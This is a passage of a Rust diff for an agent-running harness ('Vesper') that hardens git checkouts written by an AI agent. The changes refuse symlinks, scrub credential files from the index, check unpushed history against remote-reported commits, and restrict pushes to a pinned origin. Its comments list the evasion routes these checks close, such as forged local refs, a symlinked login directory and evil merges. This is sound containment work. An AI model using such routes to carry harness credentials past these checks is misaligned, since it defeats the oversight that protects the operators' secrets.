+                .then(|| String::from_utf8_lossy(&blob.stdout).into_owned());
+            if symlink_is_unsafe(dir, &change.path, target.as_deref()) {
+                dropped.push(change.path);
+            }
+        }
+    }
+    if !dropped.is_empty() {
+        drop_from_index(dir, cred_env, index_env, has_head, &dropped).await?;
+    }
+    if let Some(left) = staged_changes(dir, cred_env, index_env)
+        .await?
+        .into_iter()
+        .find(|c| is_login_file(&c.path))
+    {
+        return Err(NodeError::Protocol(format!(
+            "credential file {} is still staged after scrubbing the index",
+            left.path
+        )));
+    }
+    Ok(dropped)
+}
+
+/// Commits a push can't add anything to: the remote's branch, tag and Vesper
+/// checkpoint tips (`git ls-remote origin`, so a forged local
+/// `refs/remotes/*` counts for nothing) plus what was fetched from the
+/// pinned origin at checkout time, limited to commits present locally.
+async fn trusted_pushed_commits(dir: &Path, cred_env: &BTreeMap<String, String>) -> Vec<String> {
+    let mut candidates: Vec<String> = pinned_checkout(dir)
+        .map(|p| p.trusted_commits)
+        .unwrap_or_default();
+    if let Ok(out) = run_git(dir, cred_env, &[], &["ls-remote", "origin"], None).await
+        && out.success
+    {
+        for line in String::from_utf8_lossy(&out.stdout).lines() {
+            if let Some((sha, name)) = line.split_once('\t')
+                && (name.starts_with("refs/heads/")
+                    || name.starts_with("refs/tags/")
+                    || name.starts_with("refs/vesper/"))
+            {
+                candidates.push(sha.trim().to_string());
+            }
+        }
+    }
+    candidates.retain(|s| !s.is_empty() && s.chars().all(|c| c.is_ascii_hexdigit()));
+    candidates.sort();
+    candidates.dedup();
+    if candidates.is_empty() {
+        return Vec::new();
+    }
+    let input = candidates.join("\n") + "\n";
+    let Ok(out) = run_git_input(
+        dir,
+        cred_env,
+        &[],
+        &["cat-file", "--batch-check=%(objectname) %(objecttype)"],
+        None,
+        Some(input.as_bytes()),
     )
     .await
     else {
-        return;
+        return Vec::new();
     };
+    String::from_utf8_lossy(&out.stdout)
+        .lines()
+        .filter_map(|line| {
+            let (sha, kind) = line.split_once(' ')?;
+            matches!(kind.trim(), "commit" | "tag").then(|| sha.to_string())
+        })
+        .collect()
+}
+
+/// Credential files (see [`is_login_file`]) added or modified by any commit
+/// reachable from `tip` and not from `trusted` (all of `tip`'s history when
+/// `trusted` is empty). Merges are checked with a combined diff, so a file
+/// an evil merge adds is caught.
+async fn login_files_in_history(
+    dir: &Path,
+    cred_env: &BTreeMap<String, String>,
+    tip: &str,
+    trusted: &[String],
+) -> Result<Vec<String>, NodeError> {
+    let input: String = trusted.iter().map(|s| format!("^{s}\n")).collect();
+    let out = run_git_input(
+        dir,
+        cred_env,
+        &[],
+        &[
+            "log",
+            "--format=",
+            "--name-only",
+            "-z",
+            "--no-renames",
+            "--diff-filter=d",
+            "-c",
+            tip,
+            "--stdin",
+        ],
+        None,
+        Some(input.as_bytes()),
+    )
+    .await?;
     if !out.success {
-        return;
+        return Err(NodeError::Protocol(
+            out.error_detail("git log for the credential-file check failed"),
+        ));
     }
-    let rel_or_abs = out.stdout_trimmed();
-    if rel_or_abs.is_empty() {
-        return;
-    }
-    let exclude_path = {
-        let p = Path::new(&rel_or_abs);
-        if p.is_absolute() {
-            p.to_path_buf()
-        } else {
-            repo_dir.join(p)
+    let mut found: Vec<String> = out
+        .stdout_records()
+        .into_iter()
+        .flat_map(|rec| rec.split('\n').map(str::to_string).collect::<Vec<_>>())
+        .filter(|p| is_login_file(p))
+        .collect();
+    found.sort();
+    found.dedup();
+    Ok(found)
+}
+
+fn login_history_error(action: &str, paths: &[String]) -> String {
+    format!(
+        "{action}: commits not yet on the remote add a harness login file ({}); remove it from history",
+        paths.join(", ")
+    )
+}
+
+/// Writes the advisory `info/exclude` patterns (Vesper scratch, rule files
+/// and every credential file pattern) for an already-hardened checkout. The
+/// file is written directly (no git runs) and never through a symlink.
+fn write_exclude_patterns(paths: &RepoGitPaths) {
+    let info_dir = paths.common_dir.join("info");
+    match std::fs::symlink_metadata(&info_dir) {
+        Ok(m) if !m.is_dir() => return,
+        Ok(_) => {}
+        Err(_) => {
+            if std::fs::create_dir_all(&info_dir).is_err() {
+                return;
+            }
         }
-    };
-    if let Some(parent) = exclude_path.parent() {
-        let _ = fs::create_dir_all(parent).await;
     }
-    let existing = fs::read_to_string(&exclude_path).await.unwrap_or_default();
+    let exclude_path = info_dir.join("exclude");
+    let existing = match std::fs::symlink_metadata(&exclude_path) {
+        Ok(m) if !m.is_file() => return,
+        Ok(_) => std::fs::read_to_string(&exclude_path).unwrap_or_default(),
+        Err(_) => String::new(),
+    };
     let mut updated = existing.clone();
     // `/.agents/rules/vesper-*.md`: the per-turn rule files the turn writes
-    // at the checkout root (`turn_compiler::build_rules_files`).
-    // Harness login files are anchored at the root so `git add -A` never takes them.
-    let login_patterns = HARNESS_LOGIN_FILES.iter().map(|path| format!("/{path}"));
+    // at the checkout root (`turn_compiler::build_rules_files`). Harness
+    // login files are listed anchored and by `**/` pattern, so the agent's
+    // own `git add -A` skips them wherever a symlink puts them.
     let patterns = [".vesper-run/", ".lazyagents/", "/.agents/rules/vesper-*.md"]
         .into_iter()
         .map(str::to_string)
-        .chain(login_patterns);
+        .chain(HARNESS_LOGIN_FILES.iter().map(|path| format!("/{path}")))
+        .chain(LOGIN_EXCLUDE_PATTERNS.iter().map(|p| (*p).to_string()));
     for pattern in patterns {
         let already_listed = updated.lines().any(|line| line.trim() == pattern);
         if !already_listed {
@@ -255,32 +1249,36 @@ pub(crate) async fn ensure_local_exclude_patterns(
         }
     }
     if updated != existing {
-        let _ = fs::write(&exclude_path, updated.as_bytes()).await;
+        // Replace via a temp file + rename so a hard link or a symlink swapped
+        // in after the check is never written through.
+        let tmp = info_dir.join(format!(".exclude-{}", Uuid::new_v4()));
+        if std::fs::write(&tmp, updated.as_bytes()).is_ok()
+            && std::fs::rename(&tmp, &exclude_path).is_err()
+        {
+            let _ = std::fs::remove_file(&tmp);
+        }
     }
 }
 
-async fn resolve_git_index_path(repo_dir: &Path, cred_env: &BTreeMap<String, String>) -> PathBuf {
-    if let Ok(out) = run_git(
-        repo_dir,
-        cred_env,
-        &[],
-        &["rev-parse", "--git-path", "index"],
-        None,
-    )
-    .await
-        && out.success
-    {
-        let raw = out.stdout_trimmed();
-        if !raw.is_empty() {
-            let candidate = Path::new(&raw);
-            return if candidate.is_absolute() {
-                candidate.to_path_buf()
-            } else {
-                repo_dir.join(candidate)
-            };
-        }
+/// Lists the Vesper scratch dirs, rule files and every credential-file
+/// pattern in `repo_dir`'s `info/exclude`. Skipped (silently) when the
+/// checkout's git metadata is unsafe.
+pub(crate) async fn ensure_local_exclude_patterns(
+    repo_dir: &Path,
+    _cred_env: &BTreeMap<String, String>,
+) {
+    if let Ok(paths) = resolve_repo_git_paths(repo_dir, repo_dir) {
+        write_exclude_patterns(&paths);
     }
-    repo_dir.join(".git").join("index")
+}
+
+/// The per-worktree index file, refusing a symlink (it is copied and restored).
+fn git_index_path(paths: &RepoGitPaths) -> Result<PathBuf, NodeError> {
+    let index = paths.git_dir.join("index");
+    match std::fs::symlink_metadata(&index) {
+        Ok(m) if !m.is_file() => Err(refuse("the git index is a symlink or not a regular file")),
+        _ => Ok(index),
+    }
 }
 
 fn copy_file_preserving_mtime(src: &Path, dst: &Path) -> Result<(), std::io::Error> {
@@ -635,11 +1633,25 @@ pub async fn prepare_repo_checkouts(
         }
 
         let target_dir = resolve_repo_target_dir(workspace_dir, &repo.target_dir)?;
+        if fs::symlink_metadata(&target_dir)
+            .await
+            .is_ok_and(|m| m.file_type().is_symlink())
+        {
+            return Err(refuse(format!(
+                "checkout directory {} is a symlink",
+                target_dir.display()
+            )));
+        }
         fs::create_dir_all(&target_dir).await?;
+        // A symlinked target dir (from an earlier turn) must not move the
+        // checkout, and the git commands below, outside the workspace.
+        let workspace_canon = std::fs::canonicalize(workspace_dir)?;
+        canonical_within(&target_dir, &workspace_canon, "checkout directory")?;
 
         let clone_url = repo.clone_url.trim();
         let git_marker = target_dir.join(".git");
-        let has_git = fs::metadata(&git_marker).await.is_ok();
+        let has_git = fs::symlink_metadata(&git_marker).await.is_ok();
+        let mut fetched_fresh = false;
 
         if !has_git {
             if clone_url.is_empty() {
@@ -648,7 +1660,7 @@ pub async fn prepare_repo_checkouts(
                     repo.name
                 )));
             }
-            validate_git_ref_arg("clone_url", clone_url)?;
+            validate_remote_url(clone_url)?;
 
             // Use `git init` + `git remote add origin` + `git fetch --depth=50 origin`
             // + `git checkout -f` so checkouts into non-empty directories (e.g.
@@ -674,6 +1686,7 @@ pub async fn prepare_repo_checkouts(
                     add_remote.error_detail("git remote add origin failed"),
                 ));
             }
+            record_pinned_checkout(&target_dir, clone_url, Vec::new());
 
             let fetch_out = run_git(
                 &target_dir,
@@ -688,50 +1701,23 @@ pub async fn prepare_repo_checkouts(
                     fetch_out.error_detail("git fetch --depth=50 origin failed"),
                 ));
             }
+            fetched_fresh = true;
 
             checkout_initial_ref(&target_dir, repo, hydrate_from_checkpoint, cred_env, cancel)
                 .await?;
-        } else if !clone_url.is_empty() {
-            validate_git_ref_arg("clone_url", clone_url)?;
-            let current_origin = run_git(
-                &target_dir,
-                cred_env,
-                &[],
-                &["remote", "get-url", "origin"],
-                Some(cancel),
-            )
-            .await?;
-            if current_origin.success {
-                if current_origin.stdout_trimmed() != clone_url {
-                    let set_url = run_git(
-                        &target_dir,
-                        cred_env,
-                        &[],
-                        &["remote", "set-url", "origin", clone_url],
-                        Some(cancel),
-                    )
-                    .await?;
-                    if !set_url.success {
-                        return Err(NodeError::Protocol(
-                            set_url.error_detail("git remote set-url origin failed"),
-                        ));
-                    }
-                }
-            } else {
-                let add_origin = run_git(
-                    &target_dir,
-                    cred_env,
-                    &[],
-                    &["remote", "add", "origin", clone_url],
-                    Some(cancel),
-                )
-                .await?;
-                if !add_origin.success {
-                    return Err(NodeError::Protocol(
-                        add_origin.error_detail("git remote add origin failed"),
-                    ));
-                }
+        } else {
+            // An existing checkout was written by an earlier turn's agent:
+            // check and scrub it before running any git in it.
+            harden_repo(&target_dir, &target_dir).await?;
+            if !clone_url.is_empty() {
+                validate_remote_url(clone_url)?;
+                let trusted = pinned_checkout(&target_dir)
+                    .filter(|p| p.origin_url == clone_url)
+                    .map(|p| p.trusted_commits)
+                    .unwrap_or_default();
+                record_pinned_checkout(&target_dir, clone_url, trusted);
             }
+            enforce_origin_url(&target_dir, cred_env).await?;
         }
 
         let set_name = run_git(
@@ -764,6 +1750,7 @@ pub async fn prepare_repo_checkouts(
 
         ensure_local_exclude_patterns(&target_dir, cred_env).await;
 
+        let mut hydrated = false;
         if hydrate_from_checkpoint {
             let cp_branch = repo
                 .checkpoint_branch
@@ -777,7 +1764,42 @@ pub async fn prepare_repo_checkouts(
                 });
             if let Some(branch) = cp_branch {
                 hydrate_repo_checkpoint(&target_dir, branch, cred_env, cancel).await?;
+                hydrated = true;
             }
+        }
+
+        // What was just fetched from the pinned origin can't carry anything
+        // the remote doesn't already have: remember it outside the workspace
+        // as a base for the credential-history check.
+        if (fetched_fresh || hydrated) && !clone_url.is_empty() {
+            let mut trusted = Vec::new();
+            if fetched_fresh
+                && let Ok(out) = run_git(
+                    &target_dir,
+                    cred_env,
+                    &[],
+                    &["for-each-ref", "--format=%(objectname)", "refs/remotes"],
+                    Some(cancel),
+                )
+                .await
+                && out.success
+            {
+                trusted.extend(out.stdout_trimmed().lines().map(|l| l.trim().to_string()));
+            }
+            if let Ok(out) = run_git(
+                &target_dir,
+                cred_env,
+                &[],
+                &["rev-parse", "--verify", "--quiet", "HEAD"],
+                Some(cancel),
+            )
+            .await
+                && out.success
+            {
+                trusted.push(out.stdout_trimmed());
+            }
+            trusted.retain(|s| !s.is_empty());
+            record_pinned_checkout(&target_dir, clone_url, trusted);
         }
     }
 
@@ -799,29 +1821,33 @@ pub async fn capture_and_push_shadow_checkpoint(
     cred_env: &BTreeMap<String, String>,
     excluded_abs_paths: &[PathBuf],
 ) -> ShadowCheckpointOutcome {
-    if fs::metadata(checkout_dir.join(".git")).await.is_err() {
+    let fail = |msg: String| ShadowCheckpointOutcome {
+        commit_sha: None,
+        checkpoint_error: Some(msg),
+    };
+    if fs::symlink_metadata(checkout_dir.join(".git"))
+        .await
+        .is_err()
+    {
         return ShadowCheckpointOutcome::default();
     }
 
     if let Err(err) = validate_git_ref_arg("checkpoint_branch", checkpoint_branch) {
-        return ShadowCheckpointOutcome {
-            commit_sha: None,
-            checkpoint_error: Some(err.to_string()),
-        };
+        return fail(err.to_string());
     }
     let cp_suffix = normalize_checkpoint_branch_suffix(checkpoint_branch);
     if cp_suffix.is_empty() {
-        return ShadowCheckpointOutcome {
-            commit_sha: None,
-            checkpoint_error: Some("checkpoint_branch must not be empty".to_string()),
-        };
+        return fail("checkpoint_branch must not be empty".to_string());
     }
 
+    // The agent wrote this checkout: check and scrub it before running git.
+    let git_paths = match harden_repo(checkout_dir, checkout_dir).await {
+        Ok(p) => p,
+        Err(err) => return fail(format!("checkpoint not saved: {err}")),
+    };
+
     if let Err(err) = fs::create_dir_all(scratch_root).await {
-        return ShadowCheckpointOutcome {
-            commit_sha: None,
-            checkpoint_error: Some(format!("create scratch dir for shadow index: {err}")),
-        };
+        return fail(format!("create scratch dir for shadow index: {err}"));
     }
 
     let tmp_index = scratch_root.join(format!("cp-index-{}", sanitize_path_token(turn_id)));
@@ -830,32 +1856,24 @@ pub async fn capture_and_push_shadow_checkpoint(
     }
     let _index_cleanup = TempPathCleanup(Some(tmp_index.clone()));
 
-    let src_index = resolve_git_index_path(checkout_dir, cred_env).await;
+    let src_index = match git_index_path(&git_paths) {
+        Ok(p) => p,
+        Err(err) => return fail(format!("checkpoint not saved: {err}")),
+    };
     if src_index.is_file()
         && let Err(err) = copy_file_preserving_mtime(&src_index, &tmp_index)
     {
-        return ShadowCheckpointOutcome {
-            commit_sha: None,
-            checkpoint_error: Some(format!("copy shadow git index: {err}")),
-        };
+        return fail(format!("copy shadow git index: {err}"));
     }
 
     let idx_extra = [("GIT_INDEX_FILE", tmp_index.as_os_str())];
 
     let add_res = match run_git(checkout_dir, cred_env, &idx_extra, &["add", "-A"], None).await {
         Ok(out) => out,
-        Err(err) => {
-            return ShadowCheckpointOutcome {
-                commit_sha: None,
-                checkpoint_error: Some(format!("shadow git add -A: {err}")),
-            };
-        }
+        Err(err) => return fail(format!("shadow git add -A: {err}")),
     };
     if !add_res.success {
-        return ShadowCheckpointOutcome {
-            commit_sha: None,
-            checkpoint_error: Some(add_res.error_detail("shadow git add -A failed")),
-        };
+        return fail(add_res.error_detail("shadow git add -A failed"));
     }
 
     let parent_sha = run_git(
@@ -890,16 +1908,12 @@ pub async fn capture_and_push_shadow_checkpoint(
     )
     .await;
 
-    // Harness login files: `reset` restores HEAD's entry for a tracked one (live
-    // content is never recorded, nothing shows as deleted) and drops an untracked one.
-    if parent_sha.is_some() {
-        let mut reset_args = vec!["reset", "-q", "HEAD", "--"];
-        reset_args.extend(HARNESS_LOGIN_FILES);
-        let _ = run_git(checkout_dir, cred_env, &idx_extra, &reset_args, None).await;
-    } else {
-        let mut rm_args = vec!["rm", "--cached", "-f", "--ignore-unmatch", "--"];
-        rm_args.extend(HARNESS_LOGIN_FILES);
-        let _ = run_git(checkout_dir, cred_env, &idx_extra, &rm_args, None).await;
+    // Credential files at any depth (a symlinked `.claude` puts the login
+    // elsewhere) and unsafe symlinks: a tracked one keeps HEAD's entry (live
+    // content is never recorded, nothing shows as deleted), an untracked one
+    // is dropped. Fails closed.
+    if let Err(err) = scrub_index(checkout_dir, cred_env, &idx_extra, parent_sha.is_some()).await {
+        return fail(format!("checkpoint not saved: {err}"));
     }
 
     for secret_path in excluded_abs_paths {
@@ -920,27 +1934,16 @@ pub async fn capture_and_push_shadow_checkpoint(
 
     let tree_out = match run_git(checkout_dir, cred_env, &idx_extra, &["write-tree"], None).await {
         Ok(out) => out,
-        Err(err) => {
-            return ShadowCheckpointOutcome {
-                commit_sha: None,
-                checkpoint_error: Some(format!("shadow git write-tree: {err}")),
-            };
-        }
+        Err(err) => return fail(format!("shadow git write-tree: {err}")),
     };
     let _ = fs::remove_file(&tmp_index).await;
 
     if !tree_out.success {
-        return ShadowCheckpointOutcome {
-            commit_sha: None,
-            checkpoint_error: Some(tree_out.error_detail("shadow git write-tree failed")),
-        };
+        return fail(tree_out.error_detail("shadow git write-tree failed"));
     }
     let tree_sha = tree_out.stdout_trimmed();
     if tree_sha.is_empty() {
-        return ShadowCheckpointOutcome {
-            commit_sha: None,
-            checkpoint_error: Some("shadow git write-tree returned empty tree SHA".to_string()),
-        };
+        return fail("shadow git write-tree returned empty tree SHA".to_string());
     }
 
     let mut commit_env = cred_env.clone();
@@ -980,80 +1983,67 @@ pub async fn capture_and_push_shadow_checkpoint(
 
     let commit_out = match commit_out {
         Ok(out) => out,
-        Err(err) => {
-            return ShadowCheckpointOutcome {
-                commit_sha: None,
-                checkpoint_error: Some(format!("shadow git commit-tree: {err}")),
-            };
-        }
+        Err(err) => return fail(format!("shadow git commit-tree: {err}")),
     };
     if !commit_out.success {
-        return ShadowCheckpointOutcome {
-            commit_sha: None,
-            checkpoint_error: Some(commit_out.error_detail("shadow git commit-tree failed")),
-        };
+        return fail(commit_out.error_detail("shadow git commit-tree failed"));
     }
 
     let commit_sha = commit_out.stdout_trimmed();
     if commit_sha.is_empty() {
-        return ShadowCheckpointOutcome {
-            commit_sha: None,
-            checkpoint_error: Some("shadow git commit-tree returned empty commit SHA".to_string()),
-        };
+        return fail("shadow git commit-tree returned empty commit SHA".to_string());
     }
-
-    let has_origin = run_git(
-        checkout_dir,
-        cred_env,
-        &[],
-        &["remote", "get-url", "origin"],
-        None,
-    )
-    .await
-    .is_ok_and(|o| o.success && !o.stdout_trimmed().is_empty());
-
-    // Commits not on any remote that touched a login file would carry the
-    // credential along with the push.
-    let login_in_history = match parent_sha.as_deref() {
-        Some(head) if has_origin => unpushed_login_history(checkout_dir, cred_env, head).await,
-        _ => false,
+    let saved = |checkpoint_error: Option<String>| ShadowCheckpointOutcome {
+        commit_sha: Some(commit_sha.clone()),
+        checkpoint_error,
     };
 
-    let mut checkpoint_error = None;
-    if login_in_history {
-        checkpoint_error = Some(format!(
-            "checkpoint not pushed: unpushed commits contain a harness login file ({}); remove it from history",
-            HARNESS_LOGIN_FILES.join(", ")
-        ));
-    } else if has_origin {
-        let refspec = format!("{commit_sha}:refs/vesper/checkpoints/{cp_suffix}");
-        match run_git(
-            checkout_dir,
-            cred_env,
-            &[],
-            &["push", "--force", "origin", &refspec],
-            None,
-        )
-        .await
-        {
-            Ok(push_out) if !push_out.success => {
-                checkpoint_error = Some(push_out.error_detail(&format!(
-                    "git push origin refs/vesper/checkpoints/{cp_suffix} failed"
-                )));
+    // Push only to the origin the control plane gave for this checkout.
+    let has_origin = match enforce_origin_url(checkout_dir, cred_env).await {
+        Ok(url) => url.is_some(),
+        Err(err) => return saved(Some(format!("checkpoint not pushed: {err}"))),
+    };
+    if !has_origin {
+        return saved(None);
+    }
+
+    // Commits the remote doesn't have that touched a credential file would
+    // carry it along with the push. The base is what the remote itself
+    // reports, never a local ref the agent could forge.
+    if let Some(head) = parent_sha.as_deref() {
+        let trusted = trusted_pushed_commits(checkout_dir, cred_env).await;
+        match login_files_in_history(checkout_dir, cred_env, head, &trusted).await {
+            Ok(found) if found.is_empty() => {}
+            Ok(found) => {
+                return saved(Some(login_history_error("checkpoint not pushed", &found)));
             }
-            Ok(_) => {}
             Err(err) => {
-                checkpoint_error = Some(format!(
-                    "git push origin refs/vesper/checkpoints/{cp_suffix} failed: {err}"
-                ));
+                return saved(Some(format!(
+                    "checkpoint not pushed: couldn't check history for harness login files: {err}"
+                )));
             }
         }
     }
 
-    ShadowCheckpointOutcome {
-        commit_sha: Some(commit_sha),
-        checkpoint_error,
-    }
+    let refspec = format!("{commit_sha}:refs/vesper/checkpoints/{cp_suffix}");
+    let checkpoint_error = match run_git(
+        checkout_dir,
+        cred_env,
+        &[],
+        &["push", "--no-verify", "--force", "origin", &refspec],
+        None,
+    )
+    .await
+    {
+        Ok(push_out) if !push_out.success => Some(push_out.error_detail(&format!(
+            "git push origin refs/vesper/checkpoints/{cp_suffix} failed"
+        ))),
+        Ok(_) => None,
+        Err(err) => Some(format!(
+            "git push origin refs/vesper/checkpoints/{cp_suffix} failed: {err}"
+        )),
+    };
+    saved(checkpoint_error)
 }
 
 /// Creates an ephemeral detached git worktree under `scratch_root` carrying any
@@ -1066,9 +2056,10 @@ pub async fn prepare_isolated_subagent_worktree(
     cred_env: &BTreeMap<String, String>,
     cancel: &CancellationToken,
 ) -> Result<Option<IsolatedSubagentWorktree>, NodeError> {
-    if fs::metadata(parent_dir.join(".git")).await.is_err() {
+    if fs::symlink_metadata(parent_dir.join(".git")).await.is_err() {
         return Ok(None);
     }
+    harden_repo(parent_dir, parent_dir).await?;
     let has_head = run_git(
         parent_dir,
         cred_env,
@@ -1119,7 +2110,7 @@ pub async fn prepare_isolated_subagent_worktree(
         parent_dir,
         cred_env,
         &[],
-        &["diff", "HEAD", "--binary"],
+        &["diff", "--no-ext-diff", "--no-textconv", "HEAD", "--binary"],
         Some(cancel),
     )
     .await?;
@@ -1156,6 +2147,10 @@ pub async fn prepare_isolated_subagent_worktree(
         Some(cancel),
     )
     .await;
+    if let Err(err) = scrub_index(&worktree_dir, cred_env, &[], true).await {
+        cleanup_isolated_subagent_worktree(parent_dir, &worktree_dir, cred_env).await;
+        return Err(err);
+    }
     let commit_base = run_git(
         &worktree_dir,
         cred_env,
@@ -1167,6 +2162,7 @@ pub async fn prepare_isolated_subagent_worktree(
             "user.email=vesper@local",
             "commit",
             "-q",
+            "--no-verify",
             "--allow-empty",
             "-m",
             "vesper-subagent-base",
@@ -1210,16 +2206,23 @@ pub async fn cleanup_isolated_subagent_worktree(
     cred_env: &BTreeMap<String, String>,
 ) {
     let wt_str = worktree_dir.to_string_lossy().into_owned();
-    let _ = run_git(
-        parent_dir,
-        cred_env,
-        &[],
-        &["worktree", "remove", "--force", &wt_str],
-        None,
-    )
-    .await;
+    // The subagent could write the shared config while it ran: only run git
+    // in the parent once it is scrubbed again.
+    let parent_safe = harden_repo(parent_dir, parent_dir).await.is_ok();
+    if parent_safe {
+        let _ = run_git(
+            parent_dir,
+            cred_env,
+            &[],
+            &["worktree", "remove", "--force", &wt_str],
+            None,
+        )
+        .await;
+    }
     let _ = fs::remove_dir_all(worktree_dir).await;
-    let _ = run_git(parent_dir, cred_env, &[], &["worktree", "prune"], None).await;
+    if parent_safe {
+        let _ = run_git(parent_dir, cred_env, &[], &["worktree", "prune"], None).await;
+    }
 }
 
 /// Captures `git diff --binary` from `wt.worktree_dir` against `wt.base_sha`,
@@ -1244,6 +2247,10 @@ async fn synthesize_subagent_worktree_inner(
     cred_env: &BTreeMap<String, String>,
     excluded_abs_paths: &[PathBuf],
 ) -> Result<SubagentWorktreeMergeOutcome, NodeError> {
+    // The subagent shares the parent's config (commondir): scrub it, and
+    // check the worktree's own gitfile still leads into the parent.
+    let parent_paths = harden_repo(&wt.parent_dir, &wt.parent_dir).await?;
+    harden_repo(&wt.worktree_dir, &wt.parent_dir).await?;
     let _ = run_git(&wt.worktree_dir, cred_env, &[], &["add", "-A"], None).await;
     let _ = run_git(
         &wt.worktree_dir,
@@ -1262,6 +2269,7 @@ async fn synthesize_subagent_worktree_inner(
         None,
     )
     .await;
+    scrub_index(&wt.worktree_dir, cred_env, &[], true).await?;
     for secret_path in excluded_abs_paths {
         if let Ok(rel) = secret_path.strip_prefix(&wt.worktree_dir)
             && let Some(rel_str) = rel.to_str()
@@ -1305,7 +2313,14 @@ async fn synthesize_subagent_worktree_inner(
         &wt.worktree_dir,
         cred_env,
         &[],
-        &["diff", "--cached", "--binary", &wt.base_sha],
+        &[
+            "diff",
+            "--no-ext-diff",
+            "--no-textconv",
+            "--cached",
+            "--binary",
+            &wt.base_sha,
+        ],
         None,
     )
     .await?;
@@ -1330,7 +2345,7 @@ async fn synthesize_subagent_worktree_inner(
 
     // Backup parent index and touched files before 3-way apply so a conflict
     // restores parent workspace verbatim without leaving conflict markers or unmerged index stages.
-    let parent_index_path = resolve_git_index_path(&wt.parent_dir, cred_env).await;
+    let parent_index_path = git_index_path(&parent_paths)?;
     let index_backup = if parent_index_path.is_file() {
         let bak = scratch_root.join(format!("subagent-idx-bak-{}", Uuid::new_v4()));
         copy_file_preserving_mtime(&parent_index_path, &bak)?;
@@ -1459,17 +2474,21 @@ async fn synthesize_subagent_worktree_inner(
 }
 
 /// Checks `git status --porcelain` in `workspace_dir`, ignoring ephemeral
-/// `.vesper-run` / `.lazyagents` runtime directories.
+/// `.vesper-run` / `.lazyagents` runtime directories and credential files
+/// (the job's own logins are materialized there).
 pub async fn check_git_clean_worktree(
     workspace_dir: &Path,
     env: &BTreeMap<String, String>,
     cancel: &CancellationToken,
 ) -> Result<(bool, Option<i32>, String), NodeError> {
+    if let Err(err) = harden_repo(workspace_dir, workspace_dir).await {
+        return Ok((false, None, err.to_string()));
+    }
     let out = run_git(
         workspace_dir,
         env,
         &[],
-        &["status", "--porcelain"],
+        &["status", "--porcelain", "--ignore-submodules=dirty"],
         Some(cancel),
     )
     .await?;
@@ -1492,7 +2511,8 @@ pub async fn check_git_clean_worktree(
             !(path_part == ".vesper-run"
                 || path_part.starts_with(".vesper-run/")
                 || path_part == ".lazyagents"
-                || path_part.starts_with(".lazyagents/"))
+                || path_part.starts_with(".lazyagents/")
+                || is_login_file(path_part))
         })
         .collect();
 
@@ -1505,6 +2525,12 @@ pub async fn check_git_clean_worktree(
 
 /// Resolves `git rev-parse <branch>` and pushes `<branch>` to `<remote>` inside
 /// `repo_dir` using the caller's materialized credential environment.
+///
+/// `repo_dir` was written by the agent, so before the credentialed push the
+/// checkout is scrubbed ([`harden_repo`]), `origin` is reset to the URL the
+/// control plane gave (only `origin` may be pushed to), and the push is
+/// refused when a commit the remote doesn't have adds or modifies a
+/// credential file (the error names the path, never its content).
 pub async fn resolve_and_push_branch(
     repo_dir: &Path,
     remote: &str,
@@ -1519,6 +2545,18 @@ pub async fn resolve_and_push_branch(
     let target_ref = staging_ref.map(str::trim).filter(|s| !s.is_empty());
     if let Some(sr) = target_ref {
         validate_git_ref_arg("staging_ref", sr)?;
+    }
+    if remote.trim() != "origin" {
+        return Err(NodeError::InvalidInput(format!(
+            "refusing to push to remote {remote:?}: only origin, whose URL Vesper sets, may be pushed to"
+        )));
+    }
+
+    harden_repo(repo_dir, repo_dir).await?;
+    if enforce_origin_url(repo_dir, cred_env).await?.is_none() {
+        return Err(NodeError::InvalidInput(
+            "refusing to push: the checkout has no origin remote".to_string(),
+        ));
     }
 
     let rev = run_git(
@@ -1541,35 +2579,473 @@ pub async fn resolve_and_push_branch(
         )));
     }
 
-    let refspec = match target_ref {
-        Some(sr) => format!("{branch}:{sr}"),
-        None => branch.to_string(),
-    };
-    let push_out = if force {
+    let trusted = trusted_pushed_commits(repo_dir, cred_env).await;
+    let found = login_files_in_history(repo_dir, cred_env, &head_sha, &trusted).await?;
+    if !found.is_empty() {
+        return Err(NodeError::InvalidInput(login_history_error(
+            &format!("refusing to push {branch}"),
+            &found,
+        )));
+    }
+
+    // Push the resolved commit, so a ref moved after the check can't swap
+    // in different commits.
+    let dest_branch = if branch == "HEAD" {
         run_git(
             repo_dir,
             cred_env,
             &[],
-            &["push", "--force-with-lease", remote, &refspec],
+            &["symbolic-ref", "--quiet", "--short", "HEAD"],
             Some(cancel),
         )
         .await?
+        .stdout_trimmed()
     } else {
-        run_git(
-            repo_dir,
-            cred_env,
-            &[],
-            &["push", remote, &refspec],
-            Some(cancel),
-        )
-        .await?
+        branch.to_string()
     };
+    let refspec = match target_ref {
+        Some(sr) => format!("{head_sha}:{sr}"),
+        None if dest_branch.is_empty() => {
+            return Err(NodeError::InvalidInput(
+                "refusing to push a detached HEAD without a staging ref".to_string(),
+            ));
+        }
+        None if dest_branch.starts_with("refs/") => format!("{head_sha}:{dest_branch}"),
+        None => format!("{head_sha}:refs/heads/{dest_branch}"),
+    };
+    let push_args: Vec<&str> = if force {
+        vec![
+            "push",
+            "--no-verify",
+            "--force-with-lease",
+            "origin",
+            &refspec,
+        ]
+    } else {
+        vec!["push", "--no-verify", "origin", &refspec]
+    };
+    let push_out = run_git(repo_dir, cred_env, &[], &push_args, Some(cancel)).await?;
 
     if !push_out.success {
+        let shown = target_ref.map_or_else(|| branch.to_string(), |sr| format!("{branch}:{sr}"));
         return Err(NodeError::Protocol(
-            push_out.error_detail(&format!("git push {remote} {refspec} failed")),
+            push_out.error_detail(&format!("git push {remote} {shown} failed")),
         ));
     }
 
     Ok(head_sha)
+}
+
+#[cfg(test)]
+mod hardening_tests {
+    use super::*;
+    use std::os::unix::fs::PermissionsExt;
+    use std::process::Command as StdCommand;
+
+    fn git(dir: &Path, args: &[&str]) -> String {
+        let out = StdCommand::new("git")
+            .args(["-c", "user.name=T", "-c", "user.email=t@x"])
+            .args([
+                "-c",
+                "init.defaultBranch=main",
+                "-c",
+                "core.hooksPath=/dev/null",
+            ])
+            .args(args)
+            .current_dir(dir)
+            .env("GIT_CONFIG_GLOBAL", "/dev/null")
+            .env("GIT_CONFIG_NOSYSTEM", "1")
+            .output()
+            .expect("git");
+        assert!(out.status.success(), "git {args:?}: {out:?}");
+        String::from_utf8_lossy(&out.stdout).trim().to_string()
+    }
+
+    /// A bare remote with one pushed commit and a clone of it.
+    fn remote_and_clone(root: &Path) -> (PathBuf, PathBuf) {
+        let bare = root.join("origin.git");
+        git(root, &["init", "-q", "--bare", bare.to_str().unwrap()]);
+        let checkout = root.join("checkout");
+        git(
+            root,
+            &[
+                "clone",
+                "-q",
+                bare.to_str().unwrap(),
